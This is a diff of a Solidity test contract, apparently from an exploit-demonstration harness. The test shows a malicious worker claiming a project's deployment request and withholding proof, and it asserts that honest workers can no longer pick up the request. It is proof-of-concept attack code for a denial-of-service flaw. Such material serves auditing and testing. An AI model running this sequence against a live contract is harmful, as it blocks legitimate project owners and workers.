@@ -1,50 +1,54 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_509_L08_r1 is ExhibitHarness {
-    address internal attacker = address(0xA77AC1);
-    address internal honestWorker = address(0xB0B);
-    bytes32 internal proj1 = keccak256("proj1");
-    bytes32 internal proj2 = keccak256("proj2");
+    address private constant PROJECT_OWNER = address(0xB0B);
+    address private constant WORKER_B = address(0xBEEF);
+    address private constant ATTACKER_A = address(0xBAD);
+
+    function _createDeploymentRequest(address owner, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32 reqId)
+    {
+        vm.prank(owner);
+        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://server.example");
+    }
 
     function exploit() internal override {
+        _attacker(ATTACKER_A);
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-        _attacker(attacker);
-        _victim(honestWorker);
 
-        // 1. Create two deployment requests as a normal user
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(proj1, "proposal1", "server");
-        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(proj2, "proposal2", "server");
+        bytes32 projectId1 = keccak256("project-1");
+        bytes32 projectId2 = keccak256("project-2");
 
-        // 2. Honest worker legitimately picks up req2 (probe before)
-        vm.prank(honestWorker);
+        bytes32 requestID1 = _createDeploymentRequest(PROJECT_OWNER, projectId1, "proposal-1");
+        bytes32 requestID2 = _createDeploymentRequest(PROJECT_OWNER, projectId2, "proposal-2");
+
+        // Before attack: honest worker B can pick up a fresh deployment request.
+        vm.prank(WORKER_B);
         bool okBefore = _probe(
-            "honestPickup",
+            "workerB_submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (proj2, req2))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectId2, requestID2)
         );
-        assertTrue(okBefore, "before probe failed");
+        assertTrue(okBefore, "honest worker B should be able to pick up a fresh request");
 
-        // 3. Attacker picks up req1 and withholds proof
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(proj1, req1);
+        // Attack: malicious worker A picks up project 1's request and withholds proof.
+        vm.prank(ATTACKER_A);
+        blueprint.submitDeploymentRequest(projectId1, requestID1);
 
-        // 4. Honest worker can no longer pick up req1 (probe after)
-        vm.prank(honestWorker);
+        // After attack: honest worker B cannot rescue/overwrite the pickup.
+        vm.prank(WORKER_B);
         bool okAfter = _probe(
-            "honestPickup",
+            "workerB_submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (proj1, req1))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectId1, requestID1)
         );
-        assertFalse(okAfter, "after probe succeeded: no DoS");
+        assertFalse(okAfter, "honest worker B must not be able to overwrite malicious worker A's pickup");
 
-        // 5. Honest worker cannot rescue by submitting proof (restricted to deployWorkerAddr)
-        vm.prank(honestWorker);
-        (bool rescueOk,) = address(blueprint).call(
-            abi.encodeCall(blueprint.submitProofOfDeployment, (proj1, req1, "proof1"))
-        );
-        assertFalse(rescueOk, "honest worker rescued proof");
+        (, address assignedWorker) = blueprint.requestDeploymentStatus(requestID1);
+        assertEq(assignedWorker, ATTACKER_A, "request remains assigned to malicious worker A");
     }
 }
